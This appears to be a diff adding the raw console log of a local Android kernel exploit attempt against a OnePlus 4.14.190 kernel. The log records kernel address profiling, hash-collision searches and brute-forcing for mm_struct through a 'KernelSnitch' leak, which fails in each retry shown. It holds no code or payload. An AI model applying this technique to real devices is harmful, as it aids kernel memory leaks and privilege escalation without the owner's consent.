@@ -1,0 +1,407 @@
+[21:30:04.072] [+] preload starting pid=7978
+
+[32m[+] [0mpreload starting pid=7978
+[32m[+] [0mstartup context pid=7978 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[21:30:04.091] uid_before=2000 gid=2000 euid=2000
+
+[21:30:04.096] [+] startup context pid=7978 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[32m[+] [0mstartup limits pid=7978 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+[21:30:04.099] [+] startup limits pid=7978 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[32m[+] [0mbuild config pid=7978 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+[21:30:04.103] [+] build config pid=7978 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[32m[+] [0mp0 profile pid=7978 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+[21:30:04.107] [+] p0 profile pid=7978 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:30:06.965] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:30:08.107] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:30:08.112] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:30:09.886] [*]   0000006be9ff0728
+
+[33m[*] [0m  0000006beaaebf00
+[21:30:12.331] [*]   0000006beaaebf00
+
+[33m[*] [0m  0000006beb5441c8
+[21:30:14.699] [*]   0000006beb5441c8
+
+[33m[*] [0m  0000006beb612838
+[21:30:15.526] [*]   0000006beb612838
+
+[33m[*] [0m  0000006bebd90428
+[21:30:17.431] [*]   0000006bebd90428
+
+[33m[*] [0mfound 5 collisisons
+[21:30:17.439] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[21:30:21.768] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:30:21.779] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:30:21.779] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:30:21.779] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:30:21.780] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:30:21.780] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:30:21.780] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:30:21.780] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:30:21.780] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[33m[*] [0mdone[21:30:22.670] [-] KernelSnitch mm_struct leak failed
+
+
+[21:30:22.677] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 1/12
+[21:30:25.153] [-] prepare_kernel_page retry 1/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:30:26.198] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:30:27.175] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:30:27.182] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:30:28.944] [*]   0000006be9ff0728
+
+[33m[*] [0m  0000006beaaebf00
+[21:30:31.248] [*]   0000006beaaebf00
+
+[33m[*] [0m  0000006beb5441c8
+[21:30:33.578] [*]   0000006beb5441c8
+
+[33m[*] [0m  0000006beb612838
+[21:30:34.372] [*]   0000006beb612838
+
+[33m[*] [0m  0000006bebd90428
+[21:30:36.231] [*]   0000006bebd90428
+
+[33m[*] [0mfound 5 collisisons
+[21:30:36.239] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[21:30:40.430] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[21:30:40.442] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:30:40.442] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:30:40.442] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:30:40.443] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:30:40.443] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:30:40.444] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:30:40.444] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:30:40.445] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[21:30:41.398] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[21:30:41.406] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 2/12
+[21:30:43.732] [-] prepare_kernel_page retry 2/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:30:44.790] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:30:45.717] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:30:45.727] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:30:47.365] [*]   0000006be9ff0728
+
+[33m[*] [0m  0000006beaaebf00
+[21:30:49.764] [*]   0000006beaaebf00
+
+[33m[*] [0m  0000006beb5441c8
+[21:30:52.064] [*]   0000006beb5441c8
+
+[33m[*] [0m  0000006beb612838
+[21:30:52.825] [*]   0000006beb612838
+
+[33m[*] [0m  0000006bebd90428
+[21:30:54.700] [*]   0000006bebd90428
+
+[33m[*] [0mfound 5 collisisons
+[21:30:54.707] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[21:30:58.522] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:30:58.528] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:30:58.528] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:30:58.528] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:30:58.528] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:30:58.528] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:30:58.529] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:30:58.529] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:30:58.529] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[21:30:59.386] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[21:30:59.399] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 3/12
+[21:31:01.552] [-] prepare_kernel_page retry 3/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:31:03.159] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:31:04.042] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:31:04.049] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:31:05.821] [*]   0000006be9ff0728
+
+[33m[*] [0m  0000006beaaebf00
+[21:31:08.222] [*]   0000006beaaebf00
+
+[33m[*] [0m  0000006beb5441c8
+[21:31:10.553] [*]   0000006beb5441c8
+
+[33m[*] [0m  0000006beb612838
+[21:31:11.317] [*]   0000006beb612838
+
+[33m[*] [0m  0000006bebd90428
+[21:31:13.147] [*]   0000006bebd90428
+
+[33m[*] [0mfound 5 collisisons
+[21:31:13.156] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[21:31:17.085] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[21:31:17.093] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:31:17.093] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:31:17.094] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:31:17.094] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:31:17.094] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:31:17.095] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:31:17.095] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:31:17.095] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[21:31:18.003] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[21:31:18.014] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 4/12
+[21:31:20.286] [-] prepare_kernel_page retry 4/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:31:21.780] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:31:22.724] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:31:22.730] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:31:24.538] [*]   0000006be9ff0728
+
+[33m[*] [0m  0000006beaaebf00
+[21:31:26.973] [*]   0000006beaaebf00
+
+[33m[*] [0m  0000006beb5441c8
+[21:31:29.269] [*]   0000006beb5441c8
+
+[33m[*] [0m  0000006beb612838
+[21:31:30.074] [*]   0000006beb612838
+
+[33m[*] [0m  0000006bebd90428
+[21:31:31.978] [*]   0000006bebd90428
+
+[33m[*] [0mfound 5 collisisons
+[21:31:31.987] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[21:31:36.083] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[21:31:36.094] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:31:36.094] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:31:36.095] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:31:36.095] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[21:31:36.095] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:31:36.095] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:31:36.095] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:31:36.095] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[21:31:36.949] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[21:31:36.962] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 5/12
+[21:31:39.052] [-] prepare_kernel_page retry 5/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:31:40.689] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:31:41.651] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:31:41.658] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:31:43.496] [*]   0000006be9ff0728
+
+[33m[*] [0m  0000006beaaebf00
+[21:31:45.984] [*]   0000006beaaebf00
+
+[33m[*] [0m  0000006beb5441c8
+[21:31:48.384] [*]   0000006beb5441c8
+
+[33m[*] [0m  0000006beb612838
+[21:31:49.261] [*]   0000006beb612838
+
+[33m[*] [0m  0000006bebd90428
+[21:31:51.196] [*]   0000006bebd90428
+
+[33m[*] [0mfound 5 collisisons
+[21:31:51.208] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[21:31:55.274] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+[21:31:55.283] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8080000000]
+
+[21:31:55.283] [*] [  1] start finding mm_struct [ffffff8080000000-ffffff8100000000]
+
+[21:31:55.284] [*] [  2] start finding mm_struct [ffffff8100000000-ffffff8180000000]
+
+[21:31:55.284] [*] [  4] start finding mm_struct [ffffff8200000000-ffffff8280000000]
+
+[21:31:55.284] [*] [  5] start finding mm_struct [ffffff8280000000-ffffff8300000000]
+
+[21:31:55.284] [*] [  6] start finding mm_struct [ffffff8300000000-ffffff8380000000]
+
+[21:31:55.284] [*] [  7] start finding mm_struct [ffffff8380000000-ffffff8400000000]
+
+[21:31:55.284] [*] [  3] start finding mm_struct [ffffff8180000000-ffffff8200000000]
+
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[21:31:56.144] [-] KernelSnitch mm_struct leak failed
+
+[33m[*] [0mdone
+[21:31:56.160] [*] done
+
+[31m[-] [0mprepare_kernel_page retry 6/12
+[21:31:58.308] [-] prepare_kernel_page retry 6/12
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[21:31:59.956] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[21:32:00.907] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007eda4790e0
+[21:32:00.915] [*] target    0000007eda4790e0
+
+[33m[*] [0m  0000006be9ff0728
+[21:32:02.748] [*]   0000006be9ff0728
+
